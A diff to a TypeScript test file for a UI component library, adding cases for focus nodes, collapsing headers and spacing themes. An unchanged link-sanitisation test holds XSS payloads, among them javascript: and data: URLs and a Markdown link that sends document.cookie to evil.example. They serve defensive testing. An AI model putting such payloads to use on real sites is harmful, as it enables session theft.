@@ -79,11 +79,12 @@ import {
   VectorShape,
 } from './vocabulary';
 import { AnimatedBuilder } from './animated-builder-node';
+import { Focus, FocusScope } from './focus-nodes';
 import { Listener } from './listener-node';
 import { RawGestureDetector } from './raw-gesture-detector-node';
 import { Sortable, SortableItem } from './sortable-nodes';
 import { TableViewCell } from './table-nodes';
-import { Color, ColorToken, EdgeInsets, FontFamily, Point, SizeValue, SortAnnouncements, StyleChannels, TableRange, Transform2D, type AppTheme } from './value-types';
+import { Color, ColorToken, EdgeInsets, FontFamily, Point, SizeValue, SortAnnouncements, SpaceScale, StyleChannels, TableRange, Transform2D, type AppTheme } from './value-types';
 import { Accordion } from './components/Accordion';
 import { AccordionItem } from './components/AccordionItem';
 import { ContextMenu } from './components/ContextMenu';
@@ -272,6 +273,47 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     return node;
   };
   const still = (node: unknown) => ({ node, presses: [] });
+  // The C# CollapsedBoxes: a collapsing header over a box that names every member a collapsed look can, over a resting
+  // look of its own and a transition that must leave the named members out, and a fill with a hover.
+  const collapsedBoxes = (simulated: boolean) => {
+    const header = new Pinned(
+      column(
+        0,
+        new Box(
+          new BoxStyle({
+            width: 96,
+            height: 96,
+            opacity: 0.8,
+            background: photonTheme.surface,
+            transition: new TransitionSpec(StyleChannels.colors | StyleChannels.opacity | StyleChannels.transform),
+            shadows: [new ShadowSpec(2, 4, 0, photonTheme.border)],
+            scrolled: new StyleDiff({ opacity: 0.3 }),
+            collapsed: new StyleDiff({
+              opacity: 0,
+              background: photonTheme.surfaceSubtle,
+              foreground: photonTheme.textPrimary,
+              borderColor: photonTheme.border,
+              backdropBlur: 12,
+              transform: new Transform2D(0, -8, 90, 0.5, 0.5),
+              shadows: [new ShadowSpec(4, 8, 0, photonTheme.focusRing), new ShadowSpec(1, 2, 3, photonTheme.border)],
+            }),
+          }),
+        ),
+        new Box(
+          new BoxStyle({
+            width: 80,
+            height: 32,
+            background: photonTheme.surfaceSubtle,
+            collapsed: new StyleDiff({ background: photonTheme.surface, elevation: 2 }),
+            hover: new StyleDiff({ background: photonTheme.surfaceHighlight }),
+          }),
+        ),
+      ),
+      0,
+      { collapseExtent: 144 },
+    );
+    return simulated ? new Simulated(1, header) : header;
+  };
   // The C# ControlStates: a raised surface with a hover, a focus and a press, and its pressed fill.
   const controlStates = () =>
     new Pressable(
@@ -463,9 +505,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
             hover: new StyleDiff({ transform: Transform2D.translate(0, -2) }),
           }),
         ),
-        () => {},
-        { axis: 'horizontal', min: -80, max: 0, restOffset: -80 },
-      ),
+        () => {}, 'horizontal', -80, 0, -80),
     ),
     // What only the SDK draws or hears follows the direction (C# twin, #1569): a glyph that matches the
     // direction turns through the sign the nearest [dir] sets, and a horizontal rest is written toward the end.
@@ -481,9 +521,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         'rightToLeft',
         new Draggable(
           new Box(new BoxStyle({ width: 40, height: 40, background: photonTheme.surface })),
-          () => {},
-          { axis: 'horizontal', min: -96, max: 0, restOffset: -96 },
-        ),
+          () => {}, 'horizontal', -96, 0, -96),
       ),
     ),
     'draggable-rest-normalized-rtl': still(
@@ -491,9 +529,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         'rightToLeft',
         new Draggable(
           new Box(new BoxStyle({ width: 40, height: 40, background: photonTheme.surface })),
-          () => {},
-          { axis: 'horizontal', min: 0, max: 1, restOffset: 0.25, normalized: true },
-        ),
+          () => {}, 'horizontal', 0, 1, 0.25, null, true),
       ),
     ),
     'draggable-rest-vertical-rtl': still(
@@ -501,9 +537,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         'rightToLeft',
         new Draggable(
           new Box(new BoxStyle({ width: 40, height: 40, background: photonTheme.surface })),
-          () => {},
-          { axis: 'vertical', min: 0, max: 100, restOffset: 40 },
-        ),
+          () => {}, 'vertical', 0, 100, 40),
       ),
     ),
     'drop-target': still(new DropTarget(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })), () => {})),
@@ -517,7 +551,12 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     listener: still(new Listener(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })))),
     'listener-opaque': still(new Listener(new Box(new BoxStyle({ height: 40 })), { behavior: 'opaque' })),
     'listener-translucent': still(new Listener(new Box(new BoxStyle({ height: 40 })), { behavior: 'translucent' })),
+    'listener-holds': still(new Listener(new Box(new BoxStyle({ height: 40 })), { holdsPointer: true })),
     'raw-gesture-detector': still(new RawGestureDetector(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })), [])),
+    focus: still(new Focus(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })))),
+    'focus-around-a-control': still(new Focus(new Pressable(new Box(new BoxStyle({ width: 40, height: 40 })), () => {}))),
+    'focus-scope': still(new FocusScope(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })))),
+    'focus-that-may-not-take-the-focus': still(new Focus(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })), null, false, null, false)),
     // A subtree faded along a gradient (#1938): the C# cases of the same names, written by `opacityGradientCss`.
     'opacity-mask-linear': still(
       new OpacityMask(new LinearOpacityGradient(135, [new OpacityStop(0, 1), new OpacityStop(1, 0)]), new Box(new BoxStyle({ width: SizeValue.fill, height: 40 }))),
@@ -571,10 +610,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
       ),
     ),
     'anchored-at': still(
-      new Anchored(new Box(new BoxStyle({ width: 200, height: 40 })), new Box(new BoxStyle({ width: 120, height: 80 })), {
-        at: new Point(120, 30),
-        open: true,
-      }),
+      new Anchored(new Box(new BoxStyle({ width: 200, height: 40 })), new Box(new BoxStyle({ width: 120, height: 80 })), 'bottomStart', new Point(120, 30), 4, true),
     ),
     'pinned-scrolled': still(
       new Pinned(new Box(new BoxStyle({ height: 40 })), 0, {
@@ -616,6 +652,11 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         ),
       ),
     ),
+    'pinned-collapsing': still(
+      new Pinned(new Box(new BoxStyle({ height: 200 })), 56, { collapseExtent: 144 }),
+    ),
+    'header-collapsed-boxes': still(collapsedBoxes(false)),
+    'header-collapsed-boxes-simulated': still(collapsedBoxes(true)),
     'box-hover-border-edge': still(
       new Box(
         new BoxStyle({
@@ -670,10 +711,44 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     banner: still(new Banner('destructive', VisualNode.fromString('Careful'), VisualNode.fromString('Something needs attention'))),
     toast: still(new Toast(VisualNode.fromString('Card removed'), 'info', VisualNode.fromString('Undo'), () => {})),
     stepper: still(new Stepper(3)),
-    'stepper-labelled': still(Object.assign(new Stepper(3), { label: 'quantity' })),
+    // The label is the last knob of the constructor, the others at their defaults (#2144).
+    'stepper-labelled': still(
+      new Stepper(3, null, null, undefined, undefined, undefined, undefined, undefined, undefined, 'quantity'),
+    ),
     pagination: still(new Pagination(5, 2)),
     'page-indicator': still(new PageIndicator(4, 1)),
     tooltip: still(new Tooltip(new Text('hover', 'bodyM', photonTheme.textPrimary), VisualNode.fromString('the tip'))),
+    'tooltip-around-a-lent-pressable': still(
+      new Tooltip(
+        new Pressable(new IconButton(new Icon(IconGlyph.fromIcons('info')), 'Help'), () => {}),
+        VisualNode.fromString('Opens the help'),
+      ),
+    ),
+    'pressable-with-an-empty-label-around-a-button': still(
+      new Pressable(new IconButton(new Icon(IconGlyph.fromIcons('info')), 'Help'), () => {}, { label: '' }),
+    ),
+    'pressable-around-a-link': still(
+      new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { label: 'Help' }),
+    ),
+    'pressable-around-a-pressable-around-a-link': still(
+      new Pressable(new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}), () => {}, {
+        label: 'Open',
+      }),
+    ),
+    'pressable-around-a-yielded-checkbox': still(
+      new Pressable(
+        new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { role: 'checkbox' }),
+        () => {},
+        { label: 'Open' },
+      ),
+    ),
+    'pressable-around-a-disabled-yielded-pressable': still(
+      new Pressable(
+        new Pressable(new Link('/help', new Icon(IconGlyph.fromIcons('info'))), () => {}, { disabled: true }),
+        () => {},
+        { label: 'Open' },
+      ),
+    ),
     'tooltip-escaped-message': still(
       new Tooltip(new Text('save', 'bodyM', photonTheme.textPrimary), VisualNode.fromString('Save & close <now>')),
     ),
@@ -951,9 +1026,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
           8,
           new LabelPart(new Text('Rename file', 'title', photonTheme.textPrimary)),
           new Text('The name is shared.', 'bodyM', photonTheme.textPrimary),
-        ),
-        { label: 'Settings' },
-      ),
+        ), true, 'Settings'),
     ),
     'part-outside-every-layer': still(new LabelPart(new Text('Orders', 'bodyM', photonTheme.textPrimary))),
     'layer-titled-by-a-part-inside-a-part': still(
@@ -1099,16 +1172,14 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new Link('javascript:alert(1)', new Text('script', 'bodyM', photonTheme.textPrimary)),
         new Link(' JaVa\tScRiPt:alert(1)', new Text('folded', 'bodyM', photonTheme.textPrimary)),
         new Link('mailto:team@example.com', new Text('mail', 'bodyM', photonTheme.textPrimary)),
-        new Text('', 'bodyM', photonTheme.textPrimary, 0, {
-          spans: [
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('data', null, false, { destination: 'data:text/html,<script>alert(1)</script>' }),
             new TextRun('vb', null, false, { destination: 'VBSCRIPT:msgbox' }),
             new TextRun('call', null, false, { destination: 'tel:+351210000000' }),
             new TextRun('web', null, false, { destination: 'HTTPS://example.com' }),
             new TextRun('here', null, false, { destination: '#top' }),
             new TextRun('next', null, false, { destination: 'docs/next?page=2' }),
-          ],
-        }),
+        ]),
         new Markdown(
           "[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)",
         ),
@@ -1119,16 +1190,14 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         8,
         new Link('/', new Text('home', 'bodyM', photonTheme.textPrimary)),
         new Link('//cdn.example.com/x', new Text('cdn', 'bodyM', photonTheme.textPrimary)),
-        new Text('', 'bodyM', photonTheme.textPrimary, 0, {
-          spans: [
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('Read the '),
             new TextRun('terms', null, false, { destination: '/terms' }),
             new TextRun(', the '),
             new TextRun('docs', null, false, { destination: 'https://example.com/docs' }),
             new TextRun(' and the '),
             new TextRun('cdn', null, false, { destination: '//cdn.example.com/x' }),
-          ],
-        }),
+        ]),
       ),
     ),
     // A ZERO WEIGHT (#680): the server raised it to 1 while this twin wrote the zero.
@@ -1253,6 +1322,25 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         ),
       ),
     ),
+    // A section that states another spacing scale (C# twin, #2448).
+    'theme-spacing-differ': still(new Theme(spacingTheme(6), facedLines())),
+    'theme-spacing-equal': still(new Theme(spacingTheme(4), facedLines())),
+    'theme-spacing-nested': still(
+      new Theme(spacingTheme(6), new Theme(spacingTheme(8), new Text('Pricing', 'bodyM', photonTheme.textPrimary))),
+    ),
+    'theme-spacing-nested-apart': still(
+      new Theme(
+        spacingTheme(6),
+        column(
+          8,
+          new Theme(photonTheme, column(8, new Text('inside', 'bodyM', photonTheme.textPrimary))),
+          new Text('after', 'bodyM', photonTheme.textPrimary),
+          new Theme(spacingTheme(6), new Text('again', 'bodyM', photonTheme.textPrimary)),
+        ),
+      ),
+    ),
+    'bridge-spacing-differ': still(new VisualNodeComponent(facedLines() as never, spacingTheme(6))),
+    'bridge-spacing-equal': still(new VisualNodeComponent(facedLines() as never, spacingTheme(4))),
     'shifted-centre': still(
       new Stack()
         .with(new Box(new BoxStyle({ width: 200, height: 100 })))
@@ -1303,6 +1391,11 @@ function facedDocument(): AppTheme {
 /** The section the face cases place, Photon's theme with its own faces (C# twin: `SubtreeFacesTheme.Section`). */
 function section(): AppTheme {
   return { ...photonTheme, textFamily: new FontFamily('Fraunces'), monoFamily: new FontFamily('Victor Mono') } as AppTheme;
+}
+
+/** Photon's theme on a grid of `unit` dp (C# twin: `Theme.With(spacing: SpaceScale.OnGrid(unit))`). */
+function spacingTheme(unit: number): AppTheme {
+  return { ...photonTheme, spacing: SpaceScale.onGrid(unit) } as AppTheme;
 }
 
 /** A paragraph and a line of code (C# twin: `FacedLines`). */
@@ -1479,16 +1572,11 @@ function canonical(node: HtmlNode): unknown {
   // it emits neither the channel key nor the listener that reports back through it. Recognised by
   // the key itself rather than by tag, and only there — a scroll handler anywhere else still counts.
   const scrollView = 'data-eq-scroll' in (node.attributes ?? {});
-  // A COMPOSITE's mount hook is the client's alone: it keeps the host it gives the keyboard back to
-  // (Navigable.FocusVersion, #1532), and the server has no keyboard to give. Recognised by the composite's
-  // own role, and only there: a mount hook anywhere else still counts.
-  const composite = node.attributes?.role === 'tree' || node.attributes?.role === 'grid';
   result.events = Object.keys(node.events ?? {})
     .filter(
       (name) =>
         !(entry && CLIENT_ONLY_EVENTS.has(name)) &&
-        !(scrollView && name === 'scroll') &&
-        !(composite && name === 'eq:mounted'),
+        !(scrollView && name === 'scroll'),
     )
     .sort();
   result.children = (node.children ?? []).map(canonical);
